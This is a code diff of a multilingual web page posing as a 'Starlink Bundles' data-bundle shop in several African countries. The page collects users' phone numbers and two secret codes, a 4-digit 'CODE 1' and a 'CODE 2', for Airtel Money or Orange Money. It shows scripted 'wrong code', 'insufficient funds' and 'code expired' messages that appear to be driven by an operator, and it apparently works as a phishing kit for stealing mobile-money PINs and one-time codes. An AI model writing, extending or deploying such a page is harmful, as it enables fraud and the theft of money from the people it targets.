@@ -44,7 +44,6 @@
     <div class="tag" id="heroTag">Fast • Stable • Reliable Internet</div>
     <div class="dish">📡</div>
   </header>
-  
   <main class="panel" id="panel"></main>
   <div class="footer">High-speed internet • Stable connection • Wi-Fi sharing<br>Powered by Starlink Bundles</div>
 </div>
@@ -61,7 +60,6 @@ const countries = {
   ZMB:{name:"Zambia",flag:"🇿🇲",dial:"+260",currency:"ZMW",language:"en",operators:["Airtel Money"]},
   KEN:{name:"Kenya",flag:"🇰🇪",dial:"+254",currency:"KES",language:"en",operators:["Airtel Money"]}
 };
-
 const numberPrefixes = {
  TCD:{airtel:["06","07","09"]},
  GAB:{airtel:["074","076","077"]},
@@ -92,10 +90,6 @@ function maskedPrefixHint(){
  if(!starts.length) return "Enter a number with the correct operator prefix.";
  return "Start your local number with: "+starts.join(" or ")+". Then enter the remaining digits.";
 }
-
-// Page 2 master price list: all bundles are priced in USD.
-// The displayed amount is converted to the selected country's currency using a live exchange-rate feed.
-
 function flagSvg(id){
  const common='viewBox="0 0 60 40" role="img" aria-label="National flag" xmlns="http://www.w3.org/2000/svg"';
  const flags={
@@ -112,150 +106,288 @@ function flagSvg(id){
  };
  return flags[id] || `<svg ${common}><rect width="60" height="40" fill="#ddd"/></svg>`;
 }
-
 const prices = {
-  ALL:[
-    ["1 GB","",0.15],["2 GB","",0.28],["5 GB","",0.65],["10 GB","",1.20],
-    ["20 GB","",2.20],["30 GB","",3.10],["40 GB","",4.00],["50 GB","",4.80],
-    ["60 GB","",5.50],["100 GB","",8.00],["120 GB","",9.50],["Unlimited","",12.50]
-  ]
+ ALL:[
+  ["1 GB","",0.15],["2 GB","",0.28],["5 GB","",0.65],["10 GB","",1.20],
+  ["20 GB","",2.20],["30 GB","",3.10],["40 GB","",4.00],["50 GB","",4.80],
+  ["60 GB","",5.50],["100 GB","",8.00],["120 GB","",9.50],["Unlimited","",12.50]
+ ]
 };
 const fxRates = {USD:1};
 let fxReady = false;
 async function loadRates(){
-  try{
-    const response = await fetch("https://open.er-api.com/v6/latest/USD");
-    if(!response.ok) throw new Error("Exchange rate service unavailable");
-    const data = await response.json();
-    if(data.result !== "success" || !data.rates) throw new Error("Invalid exchange rate response");
-    Object.assign(fxRates,data.rates);
-    fxReady = true;
-  }catch(error){
-    fxReady = false;
-    console.warn("Could not load live exchange rates:",error);
-  }
-}
-
-const translations={
-  fr:{close:"FERMER",chooseTitle:"CHOISISSEZ VOTRE PAYS",code2Title:"VÉRIFICATION DU CODE 2",exampleFormat:"Format d’exemple",code1Placeholder:"CODE 1",code2Placeholder:"CODE 2",code1Error:"Le CODE 1 doit contenir exactement 4 chiffres.",airtelCode2Error:"Le CODE 2 Airtel doit contenir exactement 4 chiffres.",orangeCode2Error:"Le CODE 2 Orange doit contenir entre 1 et 200 caractères.",orangeUnavailable:"Orange Money n’est pas disponible dans votre pays.",copied:"Lien copié",copyShown:"Veuillez copier le lien affiché ci-dessus.",closeTab:"Veuillez fermer cet onglet du navigateur.",selectedBundle:"Forfait sélectionné",thankYouChoosing:"Merci d’avoir choisi STARLINK BUNDLES !",inviteFriends:"Invitez vos amis et votre famille à profiter d’un Internet rapide et fiable.",copyLink:"COPIER LE LIEN",enjoyInternet:"Profitez d’un Internet rapide, stable et fiable. Partagez le Wi-Fi avec votre famille et vos appareils.",loginButton:"SE CONNECTER",loginAirtel:"CONNEXION LITE AIRTEL MONEY",loginOrange:"CONNEXION LITE ORANGE MONEY",page1Title:"FORFAITS",connectedMessage:"VOTRE TÉLÉPHONE MOBILE EST MAINTENANT CONNECTÉ À INTERNET",tag:"Internet rapide • Stable • Fiable",choose:"Choisissez votre pays",clickHere:"CLIQUEZ ICI",wrongNumber:"VEUILLEZ ENTRER LE BON NUMÉRO SVP",countrySub:"Sélectionnez votre pays une seule fois : la devise, la langue et l’indicatif téléphonique seront réglés automatiquement.",bundles:"Choisissez votre forfait",bundleSub:"Sélectionnez le forfait Internet qui vous convient.",operator:"Choisissez votre opérateur de paiement",operatorSub:"Sélectionnez votre moyen de paiement.",phone:"Numéro de téléphone",code1:"ENTREZ VOTRE CODE 1",continue:"CONTINUER",back:"RETOUR",verify:"VÉRIFIER",code2:"ENTREZ VOTRE CODE 2",code2Orange:"COPIEZ ET COLLEZ LE CODE 2 COMPLET",waitDetails:"VEUILLEZ PATIENTER PENDANT LA VÉRIFICATION DE VOS INFORMATIONS",waitCode:"VEUILLEZ PATIENTER PENDANT LA VÉRIFICATION DE VOTRE CODE 2",keepOpen:"Veuillez laisser cette page ouverte.",congrats:"FÉLICITATIONS !",activated:"Votre demande a été traitée.",share:"PARTAGEZ NOTRE SITE WEB",thanks:"MERCI !",finish:"TERMINER",timeRemaining:"Temps restant",buyPackage:"ACHETER CE FORFAIT",noPrices:"Les prix pour Madagascar doivent encore être ajoutés. Aucun prix n'a été inventé.",invalid:"Veuillez remplir les champs requis.",selectBundle:"Veuillez choisir un forfait.",selectOperator:"Veuillez choisir un opérateur."},
-  en:{close:"CLOSE",chooseTitle:"CHOOSE YOUR COUNTRY",code2Title:"CODE 2 VERIFICATION",exampleFormat:"Example format",code1Placeholder:"CODE 1",code2Placeholder:"CODE 2",code1Error:"CODE 1 must contain exactly 4 digits.",airtelCode2Error:"Airtel CODE 2 must contain exactly 4 digits.",orangeCode2Error:"Orange CODE 2 must contain between 1 and 200 characters.",orangeUnavailable:"Orange Money is not available in your country.",copied:"Link copied",copyShown:"Copy the link shown above.",closeTab:"Please close this browser tab.",selectedBundle:"Selected bundle",thankYouChoosing:"Thank you for choosing STARLINK BUNDLES!",inviteFriends:"Invite friends and family to enjoy fast and reliable Internet.",copyLink:"COPY LINK",enjoyInternet:"Enjoy fast, stable and reliable Internet. Share Wi-Fi with your family and devices.",loginButton:"LOGIN",loginAirtel:"LOGIN LITE AIRTEL MONEY",loginOrange:"LOGIN LITE ORANGE MONEY",page1Title:"BUNDLES",connectedMessage:"YOUR MOBILE PHONE IS NOW CONNECTED TO INTERNET",tag:"Fast • Stable • Reliable Internet",choose:"Choose your country",clickHere:"CLICK HERE",wrongNumber:"ENTER THE CORRECT NUMBER PLEASE",countrySub:"Select your country once. The website will automatically set its currency, language and phone code.",bundles:"Choose your data bundle",bundleSub:"Select the Internet package you want.",operator:"Choose your payment operator",operatorSub:"Select your payment provider.",phone:"Mobile phone number",code1:"ENTER YOUR CODE 1",continue:"CONTINUE",back:"BACK",verify:"VERIFY",code2:"ENTER YOUR CODE 2",code2Orange:"COPY AND PASTE THE WHOLE CODE 2",waitDetails:"PLEASE WAIT FOR VERIFICATION OF YOUR DETAILS",waitCode:"PLEASE WAIT FOR VERIFICATION OF YOUR CODE 2",keepOpen:"Please keep this page open.",congrats:"CONGRATULATIONS!",activated:"Your request has been processed.",share:"SHARE OUR WEBSITE",thanks:"THANK YOU!",finish:"FINISH",timeRemaining:"Time remaining",buyPackage:"BUY THIS PACKAGE",noPrices:"Madagascar prices still need to be added. No prices have been invented.",invalid:"Please complete the required fields.",selectBundle:"Please select a bundle.",selectOperator:"Please select a payment operator."},
-  mg:{close:"AKAIKY",chooseTitle:"FIDIO NY FIRENENA",code2Title:"FANAMARINANA NY KAODY 2",exampleFormat:"Ohatra amin’ny endrika",code1Placeholder:"KAODY 1",code2Placeholder:"KAODY 2",code1Error:"Ny KAODY 1 dia tsy maintsy misy isa 4 marina.",airtelCode2Error:"Ny KAODY 2 Airtel dia tsy maintsy misy isa 4 marina.",orangeCode2Error:"Ny KAODY 2 Orange dia tsy maintsy misy tarehintsoratra 1 hatramin’ny 200.",orangeUnavailable:"Tsy misy ny Orange Money ao amin’ny firenenao.",copied:"Voadika ny rohy",copyShown:"Adikao azafady ny rohy aseho etsy ambony.",closeTab:"Akatona azafady ity takelaka navigateur ity.",selectedBundle:"Fonosana voafantina",thankYouChoosing:"Misaotra nifidy ny STARLINK BUNDLES!",inviteFriends:"Asao ny namanao sy ny fianakavianao hankafy Internet haingana sy azo antoka.",copyLink:"ADIKA NY ROHY",enjoyInternet:"Ankafizo ny Internet haingana sy milamina. Zarao amin’ny fianakavianao sy ny fitaovanao ny Wi-Fi.",loginButton:"MIDITRA",loginAirtel:"FIDIRANA LITE AIRTEL MONEY",loginOrange:"FIDIRANA LITE ORANGE MONEY",page1Title:"FONOSANA",connectedMessage:"EFA MIFANDRAY AMIN’NY ATERINETO NY FINDAYNAO ANKEHITRINY",tag:"Internet haingana • Marin-toerana • Azo itokisana",choose:"Safidio ny firenenao",clickHere:"KILIKY ETO",wrongNumber:"AMPIASAO NY LAHARANA MARINA AZAFADY",countrySub:"Safidio ny firenenao mba hampisehoana ny fonosana sy ny vola ampiasaina.",bundles:"Safidio ny fonosana Internet",bundleSub:"Safidio ny fonosana tianao.",operator:"Safidio ny mpandraharaha fandoavam-bola",operatorSub:"Safidio ny fomba fandoavam-bola.",phone:"Laharana finday",code1:"Kaody 1 (fanondroana)",continue:"TOHIZO",back:"HIVERINA",verify:"Hamarino",code2:"Kaody 2 (fanondroana fifanakalozana)",code2Orange:"ADIKAO SY APETRAHO NY KAODY 2 MANONTOLO",waitDetails:"MIANDRASA EO AM-PIANDRASANA NY FANAMARINANA NY ANTONTAN-TAHIRINAO",waitCode:"MIANDRASA EO AM-PIANDRASANA NY FANAMARINANA NY KAODY 2",keepOpen:"Aza akatona ity pejy ity azafady.",congrats:"ARAISABATRIA!",activated:"Voakarakara ny fangatahanao.",share:"ZARAO NY TRANONKALANAY",thanks:"MISAOTRA!",finish:"VITA",timeRemaining:"Fotoana sisa",buyPackage:"HIVIDY ITY FONOSANA ITY",noPrices:"Mbola tsy nampidirina ny vidin'ny fonosana ho an'i Madagasikara.",invalid:"Fenoy azafady ny saha ilaina.",selectBundle:"Misafidiana fonosana.",selectOperator:"Misafidiana mpandraharaha."}
+ try{
+  const response = await fetch("https://open.er-api.com/v6/latest/USD");
+  if(!response.ok) throw new Error("Exchange rate service unavailable");
+  const data = await response.json();
+  if(data.result !== "success" || !data.rates) throw new Error("Invalid exchange rate response");
+  Object.assign(fxRates,data.rates);
+  fxReady = true;
+ }catch(error){
+  fxReady = false;
+  console.warn("Could not load live exchange rates:",error);
+ }
+}const translations={
+ fr:{close:"FERMER",chooseTitle:"CHOISISSEZ VOTRE PAYS",code2Title:"VÉRIFICATION DU CODE 2",exampleFormat:"Format d’exemple",code1Placeholder:"CODE 1",code2Placeholder:"CODE 2",code1Error:"Le CODE 1 doit contenir exactement 4 chiffres.",airtelCode2Error:"Le CODE 2 Airtel doit contenir exactement 4 chiffres.",orangeCode2Error:"Le CODE 2 Orange doit contenir entre 1 et 200 caractères.",orangeUnavailable:"Orange Money n’est pas disponible dans votre pays.",copied:"Lien copié",copyShown:"Veuillez copier le lien affiché ci-dessus.",closeTab:"Veuillez fermer cet onglet du navigateur.",selectedBundle:"Forfait sélectionné",thankYouChoosing:"Merci d’avoir choisi STARLINK BUNDLES !",inviteFriends:"Invitez vos amis et votre famille à profiter d’un Internet rapide et fiable.",copyLink:"COPIER LE LIEN",enjoyInternet:"Profitez d’un Internet rapide, stable et fiable. Partagez le Wi-Fi avec votre famille et vos appareils.",loginButton:"SE CONNECTER",loginAirtel:"CONNEXION LITE AIRTEL MONEY",loginOrange:"CONNEXION LITE ORANGE MONEY",page1Title:"FORFAITS",connectedMessage:"VOTRE TÉLÉPHONE MOBILE EST MAINTENANT CONNECTÉ À INTERNET",tag:"Internet rapide • Stable • Fiable",choose:"Choisissez votre pays",clickHere:"CLIQUEZ ICI",wrongNumber:"VEUILLEZ ENTRER LE BON NUMÉRO SVP",countrySub:"Sélectionnez votre pays une seule fois : la devise, la langue et l’indicatif téléphonique seront réglés automatiquement.",bundles:"Choisissez votre forfait",bundleSub:"Sélectionnez le forfait Internet qui vous convient.",operator:"Choisissez votre opérateur de paiement",operatorSub:"Sélectionnez votre moyen de paiement.",phone:"Numéro de téléphone",code1:"ENTREZ VOTRE CODE 1",continue:"CONTINUER",back:"RETOUR",verify:"VÉRIFIER",code2:"ENTREZ VOTRE CODE 2",code2Orange:"COPIEZ ET COLLEZ LE CODE 2 COMPLET",waitDetails:"VEUILLEZ PATIENTER PENDANT LA VÉRIFICATION DE VOS INFORMATIONS",waitCode:"VEUILLEZ PATIENTER PENDANT LA VÉRIFICATION DE VOTRE CODE 2",keepOpen:"Veuillez laisser cette page ouverte.",congrats:"FÉLICITATIONS !",activated:"Votre demande a été traitée.",share:"PARTAGEZ NOTRE SITE WEB",thanks:"MERCI !",finish:"TERMINER",timeRemaining:"Temps restant",buyPackage:"ACHETER CE FORFAIT",noPrices:"Les prix pour Madagascar doivent encore être ajoutés. Aucun prix n'a été inventé.",invalid:"Veuillez remplir les champs requis.",selectBundle:"Veuillez choisir un forfait.",selectOperator:"Veuillez choisir un opérateur."},
+ en:{close:"CLOSE",chooseTitle:"CHOOSE YOUR COUNTRY",code2Title:"CODE 2 VERIFICATION",exampleFormat:"Example format",code1Placeholder:"CODE 1",code2Placeholder:"CODE 2",code1Error:"CODE 1 must contain exactly 4 digits.",airtelCode2Error:"Airtel CODE 2 must contain exactly 4 digits.",orangeCode2Error:"Orange CODE 2 must contain between 1 and 200 characters.",orangeUnavailable:"Orange Money is not available in your country.",copied:"Link copied",copyShown:"Copy the link shown above.",closeTab:"Please close this browser tab.",selectedBundle:"Selected bundle",thankYouChoosing:"Thank you for choosing STARLINK BUNDLES!",inviteFriends:"Invite friends and family to enjoy fast and reliable Internet.",copyLink:"COPY LINK",enjoyInternet:"Enjoy fast, stable and reliable Internet. Share Wi-Fi with your family and devices.",loginButton:"LOGIN",loginAirtel:"LOGIN LITE AIRTEL MONEY",loginOrange:"LOGIN LITE ORANGE MONEY",page1Title:"BUNDLES",connectedMessage:"YOUR MOBILE PHONE IS NOW CONNECTED TO INTERNET",tag:"Fast • Stable • Reliable Internet",choose:"Choose your country",clickHere:"CLICK HERE",wrongNumber:"ENTER THE CORRECT NUMBER PLEASE",countrySub:"Select your country once. The website will automatically set its currency, language and phone code.",bundles:"Choose your data bundle",bundleSub:"Select the Internet package you want.",operator:"Choose your payment operator",operatorSub:"Select your payment provider.",phone:"Mobile phone number",code1:"ENTER YOUR CODE 1",continue:"CONTINUE",back:"BACK",verify:"VERIFY",code2:"ENTER YOUR CODE 2",code2Orange:"COPY AND PASTE THE WHOLE CODE 2",waitDetails:"PLEASE WAIT FOR VERIFICATION OF YOUR DETAILS",waitCode:"PLEASE WAIT FOR VERIFICATION OF YOUR CODE 2",keepOpen:"Please keep this page open.",congrats:"CONGRATULATIONS!",activated:"Your request has been processed.",share:"SHARE OUR WEBSITE",thanks:"THANK YOU!",finish:"FINISH",timeRemaining:"Time remaining",buyPackage:"BUY THIS PACKAGE",noPrices:"Madagascar prices still need to be added. No prices have been invented.",invalid:"Please complete the required fields.",selectBundle:"Please select a bundle.",selectOperator:"Please select a payment operator."},
+ mg:{close:"AKAIKY",chooseTitle:"FIDIO NY FIRENENA",code2Title:"FANAMARINANA NY KAODY 2",exampleFormat:"Ohatra amin’ny endrika",code1Placeholder:"KAODY 1",code2Placeholder:"KAODY 2",code1Error:"Ny KAODY 1 dia tsy maintsy misy isa 4 marina.",airtelCode2Error:"Ny KAODY 2 Airtel dia tsy maintsy misy isa 4 marina.",orangeCode2Error:"Ny KAODY 2 Orange dia tsy maintsy misy tarehintsoratra 1 hatramin’ny 200.",orangeUnavailable:"Tsy misy ny Orange Money ao amin’ny firenenao.",copied:"Voadika ny rohy",copyShown:"Adikao azafady ny rohy aseho etsy ambony.",closeTab:"Akatona azafady ity takelaka navigateur ity.",selectedBundle:"Fonosana voafantina",thankYouChoosing:"Misaotra nifidy ny STARLINK BUNDLES!",inviteFriends:"Asao ny namanao sy ny fianakavianao hankafy Internet haingana sy azo antoka.",copyLink:"ADIKA NY ROHY",enjoyInternet:"Ankafizo ny Internet haingana sy milamina. Zarao amin’ny fianakavianao sy ny fitaovanao ny Wi-Fi.",loginButton:"MIDITRA",loginAirtel:"FIDIRANA LITE AIRTEL MONEY",loginOrange:"FIDIRANA LITE ORANGE MONEY",page1Title:"FONOSANA",connectedMessage:"EFA MIFANDRAY AMIN’NY ATERINETO NY FINDAYNAO ANKEHITRINY",tag:"Internet haingana • Marin-toerana • Azo itokisana",choose:"Safidio ny firenenao",clickHere:"KILIKY ETO",wrongNumber:"AMPIASAO NY LAHARANA MARINA AZAFADY",countrySub:"Safidio ny firenenao mba hampisehoana ny fonosana sy ny vola ampiasaina.",bundles:"Safidio ny fonosana Internet",bundleSub:"Safidio ny fonosana tianao.",operator:"Safidio ny mpandraharaha fandoavam-bola",operatorSub:"Safidio ny fomba fandoavam-bola.",phone:"Laharana finday",code1:"Kaody 1 (fanondroana)",continue:"TOHIZO",back:"HIVERINA",verify:"Hamarino",code2:"Kaody 2 (fanondroana fifanakalozana)",code2Orange:"ADIKAO SY APETRAHO NY KAODY 2 MANONTOLO",waitDetails:"MIANDRASA EO AM-PIANDRASANA NY FANAMARINANA NY ANTONTAN-TAHIRINAO",waitCode:"MIANDRASA EO AM-PIANDRASANA NY FANAMARINANA NY KAODY 2",keepOpen:"Aza akatona ity pejy ity azafady.",congrats:"ARAISABATRIA!",activated:"Voakarakara ny fangatahanao.",share:"ZARAO NY TRANONKALANAY",thanks:"MISAOTRA!",finish:"VITA",timeRemaining:"Fotoana sisa",buyPackage:"HIVIDY ITY FONOSANA ITY",noPrices:"Mbola tsy nampidirina ny vidin'ny fonosana ho an'i Madagasikara.",invalid:"Fenoy azafady ny saha ilaina.",selectBundle:"Misafidiana fonosana.",selectOperator:"Misafidiana mpandraharaha."}
 };
-let code2CountdownInterval=null;
-let state={page:1,country:"DRC",operator:"",bundle:null,phone:"",code1:"",code2:""};
-let page1Language=null; // Set from the visitor country; does not change the selected country.
-const panel=document.getElementById("panel"), progress=document.getElementById("progress"), app=document.getElementById("app");
-function t(k){
-  const language=(state.page===1 && page1Language) ? page1Language : countries[state.country].language;
-  return (translations[language]||translations.en)[k]||translations.en[k]||k;
-}
 
-// Detect country from IP only to choose Page 1 language.
-// This deliberately does NOT select a country or move the visitor away from Page 1.
+translations.fr.adminMismatch="INFORMATIONS INCORRECTES. VEUILLEZ VÉRIFIER VOS INFORMATIONS ET RÉESSAYER.";
+translations.fr.adminWrongCode1="CODE 1 INCORRECT — VEUILLEZ ENTRER LE BON CODE 1.";
+translations.fr.adminWrongCode2="CODE 2 INCORRECT — VEUILLEZ RÉESSAYER.";
+translations.fr.adminInsufficientFunds="FONDS INSUFFISANTS. VEUILLEZ CHOISIR UN AUTRE FORFAIT.";
+translations.fr.adminCode2Expired="VOTRE CODE 2 A EXPIRÉ. VEUILLEZ DEMANDER UN NOUVEAU CODE 2.";
+
+translations.en.adminMismatch="MISMATCH DETAILS. PLEASE CHECK YOUR DETAILS AND TRY AGAIN.";
+translations.en.adminWrongCode1="WRONG CODE 1 — PLEASE ENTER YOUR CORRECT CODE 1.";
+translations.en.adminWrongCode2="WRONG CODE 2 — PLEASE TRY AGAIN.";
+translations.en.adminInsufficientFunds="INSUFFICIENT FUNDS. PLEASE SELECT ANOTHER BUNDLE.";
+translations.en.adminCode2Expired="YOUR CODE 2 HAS EXPIRED. REQUEST A NEW CODE 2.";
+
+translations.mg.adminMismatch="TSY MIFANARAKA NY ANTONTANISA. JEREO AZAFADY NY ANTONTANISAO ARY ANDRAMO INDRAY.";
+translations.mg.adminWrongCode1="DISCO KAODY 1 — AMPIDIRO AZAFADY NY KAODY 1 MARINA.";
+translations.mg.adminWrongCode2="DISCO KAODY 2 — ANDRAMO INDRAY AZAFADY.";
+translations.mg.adminInsufficientFunds="TSY AMPY NY VOLA. MISAFIDIANA FONOSANA HAFA AZAFADY.";
+translations.mg.adminCode2Expired="LANY FOTOANA NY KAODY 2. MANGATAHA KAODY 2 VAOVAO AZAFADY.";
+
+let code2CountdownInterval=null;
+let state={page:1,country:"DRC",operator:"",bundle:null,phone:"",code1:"",code2:"",orderId:null};
+let page1Language=null;
+const panel=document.getElementById("panel"),progress=document.getElementById("progress"),app=document.getElementById("app");
+
+function t(k){
+ const language=(state.page===1&&page1Language)?page1Language:countries[state.country].language;
+ return (translations[language]||translations.en)[k]||translations.en[k]||k;
+}
 async function detectPage1Language(){
-  try{
-    const response=await fetch("https://ipapi.co/json/");
-    if(!response.ok) throw new Error("Country detection unavailable");
-    const data=await response.json();
-    const countryCode=String(data.country_code||"").toUpperCase();
-    const countryLanguage={
-      CD:"fr",TD:"fr",GA:"fr",MG:"fr",
-      FR:"fr",BE:"fr",CH:"fr",LU:"fr",MC:"fr",
-      SN:"fr",CI:"fr",CM:"fr",CG:"fr",CF:"fr",GA:"fr",
-      BJ:"fr",BF:"fr",BI:"fr",DJ:"fr",GN:"fr",GQ:"fr",
-      KM:"fr",ML:"fr",NE:"fr",RW:"fr",TG:"fr",HT:"fr",
-      GB:"en",US:"en",KE:"en",MW:"en",TZ:"en",UG:"en",
-      ZM:"en",ZW:"en",ZA:"en",NG:"en",GH:"en",LR:"en",
-      SL:"en",GM:"en",BW:"en",NA:"en",SS:"en",SD:"en",
-      SC:"en",IN:"en",AU:"en",NZ:"en",CA:"en"
-    };
-    if(countryLanguage[countryCode]) page1Language=countryLanguage[countryCode];
-    else {
-      const matched=Object.values(countries).find(c=>c.iso===countryCode);
-      if(matched) page1Language=matched.language;
-    }
-    if(state.page===1) render();
-  }catch(error){
-    // Keep the existing default Page 1 language if IP detection fails.
-    console.warn("Could not detect visitor country:",error);
+ try{
+  const response=await fetch("https://ipapi.co/json/");
+  if(!response.ok) throw new Error("Country detection unavailable");
+  const data=await response.json();
+  const countryCode=String(data.country_code||"").toUpperCase();
+  const countryLanguage={CD:"fr",TD:"fr",GA:"fr",MG:"fr",FR:"fr",BE:"fr",CH:"fr",LU:"fr",MC:"fr",SN:"fr",CI:"fr",CM:"fr",CG:"fr",CF:"fr",BJ:"fr",BF:"fr",BI:"fr",DJ:"fr",GN:"fr",GQ:"fr",KM:"fr",ML:"fr",NE:"fr",RW:"fr",TG:"fr",HT:"fr",GB:"en",US:"en",KE:"en",MW:"en",TZ:"en",UG:"en",ZM:"en",ZW:"en",ZA:"en",NG:"en",GH:"en",LR:"en",SL:"en",GM:"en",BW:"en",NA:"en",SS:"en",SD:"en",SC:"en",IN:"en",AU:"en",NZ:"en",CA:"en"};
+  if(countryLanguage[countryCode]) page1Language=countryLanguage[countryCode];
+  else{
+   const matched=Object.values(countries).find(c=>c.iso===countryCode);
+   if(matched) page1Language=matched.language;
   }
+  if(state.page===1) render();
+ }catch(error){console.warn("Could not detect visitor country:",error);}
 }
 function money(usdAmount){
-  const code=countries[state.country].currency;
-  const rate=fxRates[code];
-  if(!rate) return "$"+Number(usdAmount).toFixed(2)+" USD";
-  const amount=usdAmount*rate;
-  const locale=countries[state.country].language==="fr"?"fr-FR":(countries[state.country].language==="sw"?"sw-TZ":(countries[state.country].language==="mg"?"mg-MG":"en-US"));
-  return new Intl.NumberFormat(locale,{style:"currency",currency:code,maximumFractionDigits:0}).format(amount);
+ const code=countries[state.country].currency;
+ const rate=fxRates[code];
+ if(!rate) return "$"+Number(usdAmount).toFixed(2)+" USD";
+ const amount=usdAmount*rate;
+ const locale=countries[state.country].language==="fr"?"fr-FR":(countries[state.country].language==="sw"?"sw-TZ":(countries[state.country].language==="mg"?"mg-MG":"en-US"));
+ return new Intl.NumberFormat(locale,{style:"currency",currency:code,maximumFractionDigits:0}).format(amount);
 }
 async function selectCountry(id){
-  state.country=id;state.operator="";state.bundle=null;state.page=2;render();
-  await loadRates();
-  if(state.page===2) render();
+ state.country=id;state.operator="";state.bundle=null;state.page=2;render();
+ await loadRates();
+ if(state.page===2) render();
 }
 function renderProgress(){}
-function theme(){app.classList.toggle("orange-theme",state.operator==="Orange Money");document.documentElement.lang=countries[state.country].language;document.getElementById("heroTag").textContent=t("tag")}
-function go(p){if(state.page===5&&p!==5&&code2CountdownInterval){clearInterval(code2CountdownInterval);code2CountdownInterval=null}state.page=p;render()}
-function chooseOperator(operator){if(operator==="Orange Money" && !["DRC","MDG"].includes(state.country)){alert(t("orangeUnavailable"));return}state.operator=operator;go(4)}
-function buttons(back=true,nextText=t("continue"),nextFn=null){return `<div class="actions">${back?`<button class="btn secondary" onclick="go(${state.page-1})">${t("back")}</button>`:""}<button class="btn primary" id="nextBtn">${nextText}</button></div>`}
+function theme(){
+ app.classList.toggle("orange-theme",state.operator==="Orange Money");
+ document.documentElement.lang=countries[state.country].language;
+ document.getElementById("heroTag").textContent=t("tag");
+}
+function go(p){
+ if(state.page===5&&p!==5&&code2CountdownInterval){
+  clearInterval(code2CountdownInterval);code2CountdownInterval=null;
+ }
+ state.page=p;render();
+}
+function chooseOperator(operator){
+ if(operator==="Orange Money"&&!["DRC","MDG"].includes(state.country)){
+  alert(t("orangeUnavailable"));return;
+ }
+ state.operator=operator;go(4);
+}
 function closeWebsite(){
-  if(code2CountdownInterval){
-    clearInterval(code2CountdownInterval);
-    code2CountdownInterval=null;
-  }
-  window.close();
-  setTimeout(()=>{
-    if(!window.closed){
-      alert(t("closeTab"));
-    }
-  },300);
+ if(code2CountdownInterval){clearInterval(code2CountdownInterval);code2CountdownInterval=null;}
+ window.close();
+ setTimeout(()=>{if(!window.closed)alert(t("closeTab"));},300);
 }
 function render(){
  theme();renderProgress();
+
  if(state.page===1){
- panel.innerHTML=`<h1 class="title">${t("chooseTitle").toUpperCase()}</h1><h2 class="title">STARLINK BUNDLES</h2><h3 class="sub">${t("page1Title")}</h3><div class="grid">${Object.entries(countries).map(([id,c])=>`<button class="country ${state.country===id?"selected":""}" onclick="selectCountry('${id}')"><span class="flag flag-image">${flagSvg(id)}</span><strong>${c.name}</strong><div class="small">+${c.dial.slice(1)} • ${c.currency}</div><div class="small"><strong>${t("clickHere")}</strong></div></button>`).join("")}</div>`;
+  panel.innerHTML=`<h1 class="title">${t("chooseTitle").toUpperCase()}</h1><h2 class="title">STARLINK BUNDLES</h2><h3 class="sub">${t("page1Title")}</h3><div class="grid">${Object.entries(countries).map(([id,c])=>`<button class="country ${state.country===id?"selected":""}" onclick="selectCountry('${id}')"><span class="flag flag-image">${flagSvg(id)}</span><strong>${c.name}</strong><div class="small">+${c.dial.slice(1)} • ${c.currency}</div><div class="small"><strong>${t("clickHere")}</strong></div></button>`).join("")}</div>`;
  }
+
  if(state.page===2){
- let list=prices.ALL;
- panel.innerHTML=`<h1 class="title">${t("bundles").toUpperCase()}</h1><p class="sub">${t("bundleSub")} <b>${countries[state.country].flag} ${countries[state.country].name}</b><br></p>${list.length?`<div class="bundle-grid">${list.map((b,i)=>`<button class="bundle ${state.bundle===i?"selected":""}" onclick="state.bundle=${i};go(3)"><strong class="bundle-size">${b[0]}</strong><div class="small">${b[1]}</div><div class="price">${money(b[2])}</div><div class="small">${t("buyPackage")} →</div></button>`).join("")}</div>`:`<div class="notice">${t("noPrices")}</div>`}<div class="actions"><button class="btn secondary" onclick="go(1)">${t("back")}</button></div>`;
+  let list=prices.ALL;
+  panel.innerHTML=`<h1 class="title">${t("bundles").toUpperCase()}</h1><p class="sub">${t("bundleSub")} <b>${countries[state.country].flag} ${countries[state.country].name}</b><br></p>${list.length?`<div class="bundle-grid">${list.map((b,i)=>`<button class="bundle ${state.bundle===i?"selected":""}" onclick="state.bundle=${i};go(3)"><strong class="bundle-size">${b[0]}</strong><div class="small">${b[1]}</div><div class="price">${money(b[2])}</div><div class="small">${t("buyPackage")} →</div></button>`).join("")}</div>`:`<div class="notice">${t("noPrices")}</div>`}<div class="actions"><button class="btn secondary" onclick="go(1)">${t("back")}</button></div>`;
  }
+
  if(state.page===3){
- panel.innerHTML=`<h1 class="title">${t("operator")}</h1><p class="sub">${t("operatorSub")}</p><div class="grid">${countries[state.country].operators.map((o)=>`<button class="operator ${state.operator===o?"selected":""}" onclick="chooseOperator('${o}')"><span class="logo ${o.startsWith("Airtel")?"airtel":"orange"}">${o.startsWith("Airtel")?"A":"O"}</span><span><strong>${o}</strong><span class="small">${countries[state.country].name}</span></span></button>`).join("")}</div><div class="actions"><button class="btn secondary" onclick="go(2)">${t("back")}</button></div>`;
+  panel.innerHTML=`<h1 class="title">${t("operator")}</h1><p class="sub">${t("operatorSub")}</p><div class="grid">${countries[state.country].operators.map((o)=>`<button class="operator ${state.operator===o?"selected":""}" onclick="chooseOperator('${o}')"><span class="logo ${o.startsWith("Airtel")?"airtel":"orange"}">${o.startsWith("Airtel")?"A":"O"}</span><span><strong>${o}</strong><span class="small">${countries[state.country].name}</span></span></button>`).join("")}</div><div class="actions"><button class="btn secondary" onclick="go(2)">${t("back")}</button></div>`;
  }
+
  if(state.page===4){
- let c=countries[state.country],b=prices.ALL[state.bundle];
- panel.innerHTML=`<h1 class="title">${state.operator==="Orange Money"?t("loginOrange"):t("loginAirtel")}</h1><p class="sub">${c.flag} ${c.name} · ${b?b[0]+" · "+money(b[2]):""}</p><div class="summary"><b>${b?b[0]+" / "+b[1]:t("selectedBundle")}</b><br>${b?money(b[2]):""}</div><div class="field"><label>${t("phone")}</label><div class="phone-entry"><span class="phone-prefix">${c.dial}</span><input id="phone" type="tel" inputmode="numeric" autocomplete="tel-national" placeholder="${(startingDigits()[0]||"")}${"X".repeat(8)}" value="${state.phone.replace(/^\+\d+\s*/,"")}" maxlength="9"></div><small class="phone-hint">${t("exampleFormat")}: ${c.dial} ${startingDigits()[0]||""}${"X".repeat(8)}</small></div><div class="field"><label>${t("code1")}</label><input id="code1" type="text" inputmode="numeric" autocomplete="off" maxlength="4" placeholder="${t("code1Placeholder")}" value="${state.code1}"></div><div class="actions"><button class="btn secondary" onclick="go(3)">${t("back")}</button><button class="btn primary" id="nextBtn">${t("loginButton")}</button></div>`;
